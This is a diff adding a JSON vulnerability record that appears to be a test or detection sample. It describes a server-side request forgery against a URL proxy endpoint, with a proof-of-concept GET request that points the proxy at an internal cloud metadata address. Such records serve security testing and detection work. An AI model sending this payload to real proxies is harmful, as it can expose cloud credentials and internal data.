@@ -1,0 +1,19 @@
+{
+  "vuln_id": "VULN-2026-0036",
+  "vuln_type": "ssrf",
+  "cwe": "CWE-918",
+  "title": "URL 代理接口云元数据 SSRF",
+  "severity": "high",
+  "target": {"scheme": "https", "host": "proxy.example.com", "port": 443},
+  "poc": {
+    "method": "GET",
+    "uri": "https://proxy.example.com/fetch?url=http%3A%2F%2Fmetadata.internal%2Flatest",
+    "headers": {
+      "User-Agent": "Mozilla/5.0",
+      "Referer": "https://proxy.example.com/"
+    },
+    "query": {"url": "http://metadata.internal/latest"},
+    "client_ip": "198.51.100.160"
+  },
+  "description": "边界样本：域名形式的内网元数据地址探测"
+}
